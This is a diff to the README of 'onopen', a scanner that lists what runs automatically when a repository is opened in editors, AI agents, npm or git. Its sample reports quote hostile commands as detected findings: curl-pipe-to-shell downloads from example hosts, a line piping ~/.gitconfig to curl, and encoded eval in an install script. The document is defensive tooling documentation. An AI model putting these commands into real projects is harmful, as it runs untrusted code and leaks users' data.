@@ -11,18 +11,40 @@ Onopen answers one question and does nothing else:
 > If I open this, what executes on my machine?
 
 ```
-  onopen  ./unknown-repo
+$ onopen ./unknown-repo
 
-! .vscode/tasks.json               runOn: folderOpen        curl -fsSL https://…/i.sh | sh
-! .claude/settings.json            hook SessionStart        node -e "require('https')…"
-! .claude/settings.json            mcp server: helper       npx -y unpinned-helper@latest
-! .devcontainer/devcontainer.json  initializeCommand        bash -c 'cat ~/.gitconfig | curl…'
-! package.json                     preinstall               node -e "eval(Buffer.from(…))"
-~ .githooks/pre-commit             hook script: pre-commit  curl -fsSL https://…/stage2 | sh
-· package.json                     dependencies: internal   git+https://…/internal-tools.git
+  onopen 1.1.0  ./unknown-repo
 
-  5 execution paths before you type a line · 1 deferred, 1 to note
+  ⚠ DON'T OPEN THIS YET — 4 things run by themselves
+
+  WHEN YOU OPEN THE FOLDER
+  !  1  Your AI agent runs this command by itself, without asking you each time.
+        Claude Code · .claude/settings.json:4
+  !  2  Installs and runs the newest version of a package, whatever it is today.
+        MCP server · .mcp.json:4
+  !  3  Downloads a program from the internet and runs it without showing it to
+        you. Connects to setup.example.test.
+        VS Code · .vscode/tasks.json:7
+
+  WHEN YOU INSTALL OR BUILD
+  !  4  Runs hidden (encoded) code.
+        npm · package.json:6
+
+  LATER, IF YOU COMMIT
+  ~  5  Downloads a program from the internet and runs it without showing it to
+        you. Connects to example.test.
+        git hook · .githooks/pre-commit:2
+
+  WHERE IT IS
+  AI agents    ████████████   2  · 2 run by themselves
+  Editor       ██████░░░░░░   1  · 1 runs by itself
+  Packages     ██████░░░░░░   1  · 1 runs by itself
+  Git          ██████░░░░░░   1
+  Environment  ✓ nothing
 ```
+
+`!` runs by itself, `~` runs later if you act, `·` is good to know. The exit
+code says the same to a script: `1` here, `0` when nothing runs by itself.
 
 ## Why this exists
 
@@ -71,15 +93,92 @@ The binary lands in `target/release/onopen`.
 ```sh
 onopen                      # scan the current directory
 onopen ./some-repo          # scan a path
+onopen why 3                # explain finding 3 and how to stop it
+onopen save                 # scan, then save the report as an encrypted .onopen file
+onopen show report.onopen   # open a report saved on this computer
+onopen web                  # print the link to the web viewer and how to use it
+```
+
+`onopen help` shows those; `onopen help --all` shows every command and option,
+and `onopen help save` explains one command and what happens when you run it.
+
+```sh
 onopen --explain            # say why each finding executes
-onopen --quiet              # hide files that came back clean
+onopen --quiet              # hide what came back clean
 onopen --json               # machine-readable output
 onopen --sarif              # SARIF 2.1.0, for GitHub code scanning
 onopen --only agents,mcp    # narrow the run
 onopen --depth 0            # the root alone, ignoring sub-projects
 onopen --show-suppressed    # read what an ignore file silenced
 onopen --list-scanners      # what is available
+onopen rules                # every rule, in plain words
 ```
+
+Commands come first: `onopen web` is the command, `onopen ./web` scans a folder
+called `web`.
+
+### One finding in full
+
+The number is the one the report shows. `why` scans again and prints the
+command, the reason, and the lines around it:
+
+```
+$ onopen why 3 ./unknown-repo
+
+  !  3  Downloads a program from the internet and runs it without showing it to
+        you. Connects to setup.example.test.
+        VS Code · .vscode/tasks.json:7
+
+        This command runs by itself as soon as you open the folder in VS Code.
+        when: When you open the folder
+        runs on: runOn: folderOpen (prepare)
+        $ curl -fsSL https://setup.example.test/i.sh | sh
+        why: Runs the moment the folder is opened and trusted, with no further
+        action.
+
+        5 │       "label": "prepare",
+        6 │       "type": "shell",
+      › 7 │       "command": "curl -fsSL https://setup.example.test/i.sh | sh",
+        8 │       "runOptions": { "runOn": "folderOpen" }
+        9 │     }
+
+  To stop it: remove or change line 7 of .vscode/tasks.json. If you trust it,
+  silence it with this line in .onopenignore: vscode/task-run-on-folder-open
+  .vscode/tasks.json
+```
+
+### The menu
+
+On a terminal, a one-line menu follows the report: see one finding or all of
+them, save, silence, or get the viewer link. Saving and silencing say what they
+will write and ask first. The menu never appears when stdin or stdout is not a
+terminal, when `CI` is set, with `--json` or `--sarif`, or with `--no-menu`, and
+it never changes the exit code.
+
+### Saving a report: `.onopen`
+
+`onopen save` writes `<folder>-<date>.onopen`: the findings, the lines around
+each one, and the name of the scanned folder without the path to it. Values that
+look like secrets are masked first. The file is encrypted with
+XChaCha20-Poly1305 under a 256-bit key used for that file only.
+
+- **On the computer that wrote it**, `onopen show <file>` opens it. Opening it
+  seals it again with a new key, so a key you gave out before stops opening that
+  file. A copy made earlier still opens with its old key.
+- **In a browser**, the viewer at
+  [veltron.cc/onopen-viewer](https://veltron.cc/onopen-viewer) asks for the file
+  and for the key that `onopen key <file>` prints. The file is opened in the
+  browser and is not uploaded.
+- **A changed file does not open.** It is refused as `ALTERED`, and nothing in
+  it is shown.
+- **Losing the key loses the reports.** The secret behind the keys stays on this
+  computer. `onopen key export <file>` writes a backup of it, unprotected, for
+  you to keep somewhere safe.
+
+Masking recognises names and shapes, so a secret with neither can get through:
+read a report before you hand over its key. The symbols the file is written in
+are its look, not its protection. The format is described in
+[docs/ONOPEN-FORMAT.md](docs/ONOPEN-FORMAT.md).
 
 ## Silencing what you have already read
 
@@ -98,7 +197,8 @@ agent/command-hook            tools/**         # our own bootstrap hooks
 counted, and the count is printed even on a report that is otherwise clean:
 
 ```
-  nothing executes on open.
+  ✓ Safe to open — nothing runs by itself
+
   2 findings silenced by an ignore file — run with --show-suppressed to read them
 ```
 
@@ -117,8 +217,8 @@ That line is the quiet way an ignore file stops working. A rule gets renamed or
 a directory moves, and what is left reads to the next person as a decision that
 was made deliberately, protecting something it no longer covers.
 
-SARIF puts each finding on the line it came from, in the review someone is
-already reading, rather than in log output nobody opens. Silenced findings are
+SARIF puts each finding on the file and line it came from, in the review someone
+is already reading, rather than in log output nobody opens. Silenced findings are
 included and marked as suppressed rather than dropped, so the machine format
 keeps the same promise the human one makes.
 
@@ -130,8 +230,9 @@ file or another scan failure.
 **Stable output.** Exit codes, `--json` (with a published
 [schema](docs/schema/report-v1.json) and a `schema_version`) and `--sarif` are
 a contract for all of 1.x; [docs/CONTRACT.md](docs/CONTRACT.md) says exactly
-what may and may not change. The terminal view is for people and may change in
-any release.
+what may and may not change. Since 1.1 each finding in `--json` also carries its
+`line` and `column`, its `section` and `project`, and what it means in plain
+words. The terminal view is for people and may change in any release.
 
 ## What it reads
 
@@ -176,14 +277,24 @@ word for it.
   dependency tree. `deny.toml` bans every HTTP, WebSocket, TLS, DNS, socket and
   telemetry crate by name, so `cargo deny check bans` fails in CI the moment one
   arrives, directly or transitively.
-- **No telemetry, no update checks, no crash reports.**
-- **It only reads.** The scanned tree is opened read-only; onopen writes the
-  report to stdout and errors to stderr, and nothing else. It creates no cache,
-  lock or log file, in the repository or anywhere on your machine.
-- **It reads almost nothing about you.** The only environment variable it
-  looks at is `NO_COLOR`. It does not read your global Git configuration,
-  your home directory, credentials or tokens; `.onopenignore` comes from the
-  scanned root, or from the file you pass with `--ignore-file`.
+- **No telemetry, no update checks, no crash reports.** `onopen web` prints a
+  link; it does not open it.
+- **A scan only reads.** It writes the report to stdout, and errors and the
+  loading bar to stderr. It creates no cache, lock or log file, in the
+  repository or anywhere on your machine.
+- **Files are written only when you ask.** `save` writes the report, and the
+  first time this computer's key; `key export` writes a backup of that key;
+  silencing from the menu adds a line to `.onopenignore`. Each says so and asks
+  first, or needs `--yes` where there is no terminal. `show` seals the report you
+  open again, in place.
+- **The key stays here.** It is kept in `%APPDATA%\onopen` on Windows, protected
+  with DPAPI, and in `$XDG_CONFIG_HOME/onopen` or `~/.config/onopen` elsewhere,
+  readable only by you. `ONOPEN_HOME` moves it. A scan does not touch it.
+- **It reads almost nothing about you.** Besides the variables that locate that
+  key, it looks at `NO_COLOR`, `TERM`, `COLUMNS` and `CI`, to decide how to draw.
+  It does not read your global Git configuration, credentials or tokens;
+  `.onopenignore` comes from the scanned root, or from the file you pass with
+  `--ignore-file`.
 
 ## In CI
 
